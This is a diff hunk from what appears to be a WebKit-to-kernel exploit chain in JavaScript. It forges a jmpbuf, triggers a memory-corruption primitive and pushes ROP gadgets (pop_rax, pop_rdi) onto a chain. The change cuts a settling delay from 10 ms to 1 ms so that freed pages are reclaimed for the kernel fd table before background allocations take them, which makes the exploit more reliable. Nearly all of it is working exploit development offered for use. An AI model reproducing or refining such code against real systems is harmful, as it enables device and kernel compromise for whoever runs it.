@@ -3197,11 +3197,13 @@ return;
     forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12fdG3L = stage_view.getUint32(RESULT_OFF, true), p12fdG3H = stage_view.getUint32(RESULT_OFF + 4, true);
-    // Free both 128-page donors (256 pages), let any deferred page frees
-    // settle for 10 ms, then one dup allocates the active fd table out of the
-    // freshly freed pages.
+    // Free both 128-page donors (256 pages), then give deferred page frees
+    // only 1 ms to settle before the dup allocates the active fd table out of
+    // the freshly freed pages. The previous 10 ms window let background
+    // WebKit/kernel allocations steal the freed pages on busy profiles
+    // (P12FD_ENTRY_MISS on main users, immediate success on guest users).
     stage_write64(stage_view, p12_ts_off, 0);
-    stage_write64(stage_view, p12_ts_off + 8, 10000000);
+    stage_write64(stage_view, p12_ts_off + 8, 1000000);
     p12fdPos = P12FD_CHAIN;
     p12fdPush(targets.pop_rax); p12fdPush(480);
     p12fdPush(targets.pop_rdi); p12fdPush(p12v_fd);
